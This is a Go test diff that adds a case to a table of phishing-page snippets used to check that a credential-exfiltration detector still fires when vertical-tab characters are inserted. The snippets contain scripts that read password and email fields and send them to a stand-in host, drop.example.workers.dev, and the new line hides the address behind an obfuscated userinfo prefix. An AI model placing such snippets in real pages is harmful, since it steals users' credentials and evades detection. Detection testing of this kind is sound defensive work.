@@ -45,6 +45,7 @@ func TestVerticalTabHidesNoWorkersLogin(t *testing.T) {
 		"field made by script": "<script>i.name =\v'password'; s = i.value; " + send,
 		"field read by script": "<form action=/login><input type=password id=p></form><script>s = p.\vvalue; " + send,
 		"redirect":             "<input type=email id=e><script>location.href =\v'https://drop.example.workers.dev/?e=' + e.value</script>",
+		"redirect address":     "<input type=email id=e><script>location.href = 'https://a\vb@drop.example.workers.dev/?e=' + mail</script>",
 	} {
 		if MatchRefuted("phishing_credential_exfil", []byte(page)) {
 			t.Errorf("%s: match refuted", name)
